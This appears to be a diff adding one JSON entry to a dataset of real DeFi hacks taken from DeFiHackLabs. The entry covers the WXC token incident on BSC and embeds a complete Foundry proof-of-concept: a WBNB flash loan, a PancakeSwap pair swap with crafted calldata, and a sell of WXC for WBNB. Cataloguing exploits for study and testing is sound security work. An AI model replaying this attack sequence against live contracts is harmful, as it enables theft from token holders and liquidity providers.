@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20250801_wxctoken",
+  "slug": "wxctoken_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "WXC_Token",
+  "attack_date": "2025-08-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0x8087720eeea59f9f04787065447d52150c09643e#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.0;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n// @KeyInfo - Total Lost : 37.5 WBNB\n// Attacker : 0x476954c752a6ee04b68382c97f7560040eda7309\n// Attack Contract : 0x798465b25b68206370d99f541e11eea43288d297\n// Vulnerable Contract : 0x8087720eeea59f9f04787065447d52150c09643e\n// Attack Tx : https://bscscan.com/tx/0x1397bc7f0d284f8e2e30d0a9edd0db1f3eb0dd284c75e30d226b02bf09ad068f\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x8087720eeea59f9f04787065447d52150c09643e#code\n\n// @Analysis\n// Post-mortem : https://x.com/TenArmorAlert/status/1954774967481962832\n// Twitter Guy : https://x.com/TenArmorAlert/status/1954774967481962832\n// Hacking God : N/A\n\ncontract WXC is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 57177438 - 1;\n     uint256 flashAmount = 49150000000000000000;\n    //contracts\n    IPancakePair Cake_LP = IPancakePair(0xdA5C7eA4458Ee9c5484fA00F2B8c933393BAC965);\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IERC20 WXC  = IERC20(0x8087720EeeA59F9F04787065447D52150c09643E);\n    IPancakeRouter Router = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n    I0x8f73_ERC1967Proxy ercproxy = I0x8f73_ERC1967Proxy(0x8F73b65B4caAf64FBA2aF91cC5D4a2A1318E5D8C);\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = address(WBNB);\n    }\n\n    function testExploit() public balanceLog {\n        //implement exploit code here\n        WXC.approve(address(Router), type(uint256).max);\n        \n        WBNB.allowance(address(this), address(ercproxy));\n        WBNB.approve(address(ercproxy), type(uint256).max);\n       \n        ercproxy.flashLoan(address(WBNB), flashAmount, \"0x00\");\n    }\n\n    function onMoolahFlashLoan(uint256 assets, bytes memory data) public {\n        WBNB.approve(address(ercproxy), flashAmount);\n        \n        uint256 amt0 = 74963130190599057252979324;\n        uint256 amt1 = 1;\n\n        Cake_LP.swap(amt0, amt1, address(this), hex\"000000000014bb4cdb9cbd36b01bd1cbaebf2de08d9173bc095c0300000006000000000000cf3800000044a9059cbb000000000000000000000000da5c7ea4458ee9c5484fa00f2b8c933393bac965000000000000000000000000000000000000000000000002aa17e09796730000000000000000000000000000006f0ae91d\");\n        \n        uint256 appAmt = 115792089237316195423570985008687907853269984665640564039457584007913129639935;\n        WXC.approve(address(Router), appAmt);\n\n        \n        uint256 amtIn = 74963130190599057252979324;\n        address[] memory path = new address[](2);\n        path[0] = address(WXC);\n        path[1] = address(WBNB);\n        uint256 deadline = 1754881178;\n\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(amtIn, 0, path, address(this), deadline);\n    }\n\n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external {\n        WBNB.transfer(address(Cake_LP), flashAmount);\n    }\n\n}\n\ninterface I0x8f73_ERC1967Proxy {\n    function flashLoan(address token, uint256 assets, bytes memory data) external;\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-08/WXC_Token_exp.sol",
+    "is_unlisted": true,
+    "lost_amount": "37.5 WBNB",
+    "references": [
+      "https://x.com/TenArmorAlert/status/1954774967481962832"
+    ]
+  }
+}
